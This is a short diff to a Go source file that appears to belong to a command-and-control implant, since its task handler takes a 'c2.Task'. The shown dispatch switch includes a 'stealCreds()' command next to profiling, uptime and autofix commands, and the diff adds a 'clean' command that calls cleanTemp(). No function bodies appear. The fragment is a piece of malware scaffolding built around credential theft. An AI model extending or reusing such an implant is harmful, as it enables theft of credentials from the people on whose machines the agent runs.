@@ -449,6 +449,8 @@ func (a *Agent) handle(t *c2.Task) {
 		payload, herr = stealCreds()
 	case "profile":
 		payload, herr = profileReport()
+	case "clean":
+		payload, herr = cleanTemp()
 	case "uptime":
 		payload, herr = agentUptime()
 	case "autofix":
